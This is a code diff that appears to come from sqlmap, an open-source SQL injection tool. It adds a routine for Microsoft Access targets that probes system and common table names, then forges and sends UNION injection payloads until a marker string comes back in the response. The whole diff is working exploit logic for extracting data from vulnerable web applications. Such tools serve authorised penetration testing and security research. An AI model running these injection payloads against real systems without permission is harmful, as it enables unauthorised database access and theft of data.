@@ -13,6 +13,7 @@ import re
 from lib.core.agent import agent
 from lib.core.common import average
 from lib.core.common import Backend
+from lib.core.common import getFileItems
 from lib.core.common import getPublicTypeMembers
 from lib.core.common import isNullValue
 from lib.core.common import listToStrValue
@@ -22,6 +23,7 @@ from lib.core.common import randomInt
 from lib.core.common import randomStr
 from lib.core.common import readInput
 from lib.core.common import removeReflectiveValues
+from lib.core.common import safeSQLIdentificatorNaming
 from lib.core.common import setTechnique
 from lib.core.common import singleTimeLogMessage
 from lib.core.common import singleTimeWarnMessage
@@ -31,12 +33,14 @@ from lib.core.compat import xrange
 from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
+from lib.core.data import paths
 from lib.core.data import queries
 from lib.core.decorators import stackedmethod
 from lib.core.dicts import FROM_DUMMY_TABLE
 from lib.core.enums import DBMS
 from lib.core.enums import FUZZ_UNION_COLUMN
 from lib.core.enums import PAYLOAD
+from lib.core.settings import ACCESS_UNION_TABLES_LIMIT
 from lib.core.settings import FUZZ_UNION_ERROR_REGEX
 from lib.core.settings import FUZZ_UNION_MAX_COLUMNS
 from lib.core.settings import FUZZ_UNION_MAX_REQUESTS
@@ -246,6 +250,41 @@ def _fuzzUnionCols(place, parameter, prefix, suffix):
 
     return retVal
 
+def _findUnionTable(place, parameter, prefix, suffix, comment, count):
+    """
+    Finds a table usable inside of the (mandatory) FROM clause (Note: used for Microsoft Access, where none is guaranteed to be readable)
+    """
+
+    if kb.unionTableTried == (place, parameter):
+        return False
+
+    kb.unionTableTried = (place, parameter)
+
+    infoMsg = "searching for a table usable in UNION query"
+    logger.info(infoMsg)
+
+    tables = ["MSysAccessStorage", "MSysAccessXML"]
+    tables.extend(safeSQLIdentificatorNaming(_, True) for _ in (conf.tbl or "").split(',') if _)
+    tables.extend(safeSQLIdentificatorNaming(_, True) for _ in getFileItems(paths.COMMON_TABLES, unique=True)[:ACCESS_UNION_TABLES_LIMIT])
+
+    for table in tables:
+        phrase = randomStr(UNION_MIN_RESPONSE_CHARS)
+
+        # Note: exactly one row, regardless of the table's content
+        kb.tableFrom = "(SELECT COUNT(*) FROM %s)" % table
+        query = agent.forgeUnionQuery(unescaper.escape("'%s'" % phrase), -1, count, comment, prefix, suffix, unescaper.escape("'%s'" % phrase), PAYLOAD.WHERE.NEGATIVE)
+        payload = agent.payload(place=place, parameter=parameter, newValue=query, where=PAYLOAD.WHERE.NEGATIVE)
+        page, headers, _ = Request.queryPage(payload, place=place, content=True, raise404=False)
+
+        if phrase in "%s%s" % (page or "", listToStrValue(headers.headers if headers else None) or ""):
+            infoMsg = "table '%s' is going to be used in UNION query" % table
+            logger.info(infoMsg)
+            return True
+
+    kb.tableFrom = None
+
+    return False
+
 def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLOAD.WHERE.ORIGINAL):
     validPayload = None
     vector = None
@@ -312,7 +351,7 @@ def _unionPosition(comment, place, parameter, prefix, suffix, count, where=PAYLO
                     if not all(_ in content for _ in (phrase, phrase2)):
                         vector = (position, count, comment, prefix, suffix, kb.uChar, where, kb.unionDuplicates, True, kb.tableFrom, kb.unionTemplate)
                     elif not kb.unionDuplicates:
-                        fromTable = " FROM (%s) AS %s" % (" UNION ".join("SELECT %d%s%s" % (_, FROM_DUMMY_TABLE.get(Backend.getIdentifiedDbms(), ""), " AS %s" % randomStr() if _ == 0 else "") for _ in xrange(LIMITED_ROWS_TEST_NUMBER)), randomStr())
+                        fromTable = " FROM (%s) AS %s" % (" UNION ".join("SELECT %d%s%s" % (_, " FROM %s" % kb.tableFrom if kb.tableFrom else FROM_DUMMY_TABLE.get(Backend.getIdentifiedDbms(), ""), " AS %s" % randomStr() if _ == 0 else "") for _ in xrange(LIMITED_ROWS_TEST_NUMBER)), randomStr())
 
                         # Check for limited row output
                         query = agent.forgeUnionQuery(randQueryUnescaped, position, count, comment, prefix, suffix, kb.uChar, where, fromTable=fromTable, collate=True)
@@ -387,6 +426,9 @@ def _unionTestByCharBruteforce(comment, place, parameter, value, prefix, suffix)
     if count:
         validPayload, vector = _unionConfirm(comment, place, parameter, prefix, suffix, count)
 
+        if not all((validPayload, vector)) and Backend.isDbms(DBMS.ACCESS) and kb.orderByColumns and not conf.uFrom and _findUnionTable(place, parameter, prefix, suffix, comment, count):
+            validPayload, vector = _unionConfirm(comment, place, parameter, prefix, suffix, count)
+
         if not all((validPayload, vector)) and not all((conf.uChar, conf.dbms, kb.unionTemplate)):
             if Backend.getIdentifiedDbms() and kb.orderByColumns and kb.orderByColumns < FUZZ_UNION_MAX_COLUMNS:
                 if kb.fuzzUnionTest is None:
@@ -415,7 +457,10 @@ def _unionTestByCharBruteforce(comment, place, parameter, value, prefix, suffix)
                     conf.uChar = kb.uChar = str(randomInt(2))
                     validPayload, vector = _unionConfirm(comment, place, parameter, prefix, suffix, count)
 
-            if not conf.dbms:
+            if Backend.isDbms(DBMS.ACCESS) and not conf.uFrom:
+                warnMsg += "%susage of option '--union-from' (e.g. '--union-from=users') " % ("" if warnMsg.endswith("consider ") else "and/or ")
+
+            elif not conf.dbms:
                 if not warnMsg.endswith("consider "):
                     warnMsg += "and/or try to force the "
                 else:
